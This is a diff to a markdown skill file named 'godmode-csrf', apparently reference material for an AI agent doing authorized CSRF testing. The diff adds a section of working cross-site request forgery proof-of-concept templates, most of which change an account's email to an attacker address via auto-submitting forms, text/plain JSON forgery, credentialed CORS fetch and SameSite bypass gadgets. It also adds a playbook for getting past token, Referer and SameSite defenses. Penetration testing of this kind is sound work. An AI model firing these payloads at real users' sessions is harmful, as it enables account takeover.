@@ -1,7 +1,7 @@
 ---
 name: godmode-csrf
-description: "Cross-site request forgery for authorized web/API testing: classic form-based CSRF, JSON and multipart/text-plain content-type tricks, SameSite nuances (Lax default 2-minute window, Lax-vs-None vs Strict, Strict bypass via client-side redirect gadgets and sibling-domain XSS, Lax bypass via cookie refresh), CSRF-token flaws (missing/removable token, token not tied to session, token in cookie, method/Referer-check weaknesses), CORS-assisted CSRF, login/logout CSRF, and clickjacking overlap. Load when a state-changing request relies on cookies, when testing a token/anti-CSRF control, or when triaging a suspected CSRF."
-version: "1.0.0"
+description: "Cross-site request forgery for authorized web/API testing: classic form-based CSRF, JSON and multipart/text-plain content-type tricks, SameSite nuances (Lax default 2-minute window, Lax-vs-None vs Strict, Strict bypass via client-side redirect gadgets and sibling-domain XSS, Lax bypass via cookie refresh), CSRF-token flaws (missing/removable token, token not tied to session, token in cookie, method/Referer-check weaknesses), CORS-assisted CSRF, login/logout CSRF, gesture-jacking/DoubleClickjacking overlap, and the browser third-party-cookie phase-out context. Load when a state-changing request relies on cookies, when testing a token/anti-CSRF control, or when triaging a suspected CSRF. Companion arsenal.md (PoC templates) and bypasses.md (SameSite/token/Origin bypass trees)."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / API (cookie-authenticated)"
@@ -239,6 +239,49 @@ If the API requires a custom header (so a plain form can't forge it) but the ser
 
 ---
 
+## Payload Arsenal
+
+Curated PoC templates covering the delivery mechanisms. The **full set** — every content-type variant, SameSite-bypass gadget scaffold, WebSocket (CSWSH) handshake forge, XHR/fetch and `sendBeacon` variants, and the complete token-flaw probe matrix — is in [`arsenal.md`](arsenal.md). Fire only at test accounts you own.
+
+```html
+<!-- 1. Auto-submit form CSRF (form-urlencoded, cookie-auth, no/forgeable token) -->
+<form action="https://target.example/account/email" method="POST">
+  <input type="hidden" name="email" value="attacker@evil.test">
+</form><script>document.forms[0].submit();</script>
+
+<!-- 2. text/plain JSON forge (server parses JSON but doesn't enforce application/json).
+     The trailing split makes the whole body valid JSON: {"email":"a@evil.test","x":"=..."} -->
+<form action="https://target.example/api/account" method="POST" enctype="text/plain">
+  <input name='{"email":"attacker@evil.test","x":"' value='"}'>
+</form><script>document.forms[0].submit();</script>
+
+<!-- 3. multipart/form-data forge (frameworks that bind multipart into the same model) -->
+<form action="https://target.example/api/account" method="POST" enctype="multipart/form-data">
+  <input name="email" value="attacker@evil.test">
+</form><script>document.forms[0].submit();</script>
+```
+
+```javascript
+// 4. CORS-assisted CSRF (needs permissive credentialed CORS; sets custom header + JSON body)
+fetch('https://target.example/api/account', {method:'POST', credentials:'include',
+  headers:{'Content-Type':'application/json'}, body:'{"email":"attacker@evil.test"}'});
+
+// 5. SameSite=Lax 2-minute-window refresh gadget (attributeless cookie): open a session-
+// refreshing URL, then top-level-navigate a POST form within the window (see arsenal.md).
+window.open('https://target.example/sso/refresh');
+setTimeout(()=>document.forms[0].submit(), 1500);
+```
+
+```text
+# 6. SameSite=Strict bypass via on-site client-side redirect gadget (carries Strict cookie):
+https://target.example/post/confirm?postId=../../account/email%3Femail=attacker@evil.test
+# 7. Token-flaw one-liners (see arsenal.md for the full probe tree):
+#    drop token param | token= (empty) | reuse attacker-session token | POST->GET downgrade |
+#    settable double-submit cookie (set on a subdomain) | token of equal length/format
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Keep this table dated and sourced; refresh on every `last_verified` bump.
@@ -250,12 +293,17 @@ Keep this table dated and sourced; refresh on every `last_verified` bump.
 | ongoing | **Strict bypass via sibling-domain XSS** — subdomains are same-site; XSS there issues requests with Strict cookies (also enables CSWSH) | Sites with any XSS-vulnerable subdomain | PortSwigger SameSite labs |
 | ongoing | **text/plain JSON forgery** — forge JSON endpoints that don't enforce `application/json` using `enctype=text/plain` | JSON APIs with lax content-type checks | Intigriti / OWASP cheat sheet |
 | 2025 (technique) | **DoubleClickjacking** overlaps CSRF goals (OAuth "Allow", settings changes) by defeating framing protections via double-click timing | Sensitive one-click actions | see `godmode-clickjacking` |
+| 2024-03 | **Gesture-jacking / Cross-Window Forgery** — a URL fragment focuses a target button (`#id`), a held Enter/Space keypress on the attacker page lands on it in a popped target window; no framing, SameSite irrelevant | Sites with id'd sensitive buttons (reported: Coinbase, Yahoo) | Yibelo (textslashplain / The Register); mitigate by removing/randomizing button `id` |
+| 2024-2025 (context) | **Third-party cookie phase-out & stricter defaults** — as browsers restrict cross-site cookies, pure cross-site cookie CSRF weakens, but same-site gadgets (client-side redirect, sibling-domain XSS), token flaws, and gesture/double-click attacks are unaffected | Chrome/Edge/Safari/Firefox tightening | Chromium SameSite updates; test the target's real browser matrix |
+| debated | **Lax+POST 2-minute window** removal — community reports Chrome may have tightened/removed the attributeless-cookie POST grace period in recent builds; status is not cleanly documented | Chromium | verify against the running Chrome version; never rely on the window — treat SameSite as defense-in-depth only |
 
-Don't cite a product CSRF CVE from memory — verify number and affected versions against the vendor advisory.
+Don't cite a product CSRF CVE from memory — verify number and affected versions against the vendor advisory. The Lax+POST window is browser-version-sensitive and contested (see `bypasses.md`) — always empirically confirm on the target's actual browser build.
 
 ---
 
-## WAF / Filter / Defense Bypass
+## Bypass Playbook
+
+Each bypass is tied to the defense it defeats. The **full playbook** — the complete SameSite decision tree (None/Lax-explicit/Lax-default/Strict), every Strict-bypass gadget, the token-validation flaw tree, and Referer/Origin-check weaknesses with the exact server logic each defeats — is in [`bypasses.md`](bypasses.md).
 
 ```text
 # Referer/Origin checks that are weak:
@@ -265,11 +313,17 @@ Don't cite a product CSRF CVE from memory — verify number and affected version
   or  https://attacker.test/?target.example   -> may satisfy a naive contains() check
 - Origin checked only when present -> strip it (hard cross-site, but some server-side proxies drop it)
 
+# SameSite layer (confirm the exact attribute, it changes everything):
+- None(+Secure)        -> classic cross-site form works (token permitting)
+- Lax (explicit attr)  -> NO POST grace period; need a same-site gadget or a GET sink
+- Lax (default/unset)  -> historically the 2-min POST window (browser-version-sensitive; verify)
+- Strict               -> on-site client-side redirect gadget OR sibling-domain XSS (same-site context)
+
 # Token placed in a predictable/guessable or reflected location -> fetch-and-replay
 # Method/content-type coverage gaps -> downgrade POST->GET, swap content-type
 ```
 
-Always confirm the specific check the target uses (full-origin equality vs substring) rather than assuming.
+Always confirm the specific check the target uses (full-origin equality vs substring) rather than assuming, and read the `SameSite` attribute precisely — an explicit `SameSite=Lax` and an attributeless default behave differently.
 
 ---
 
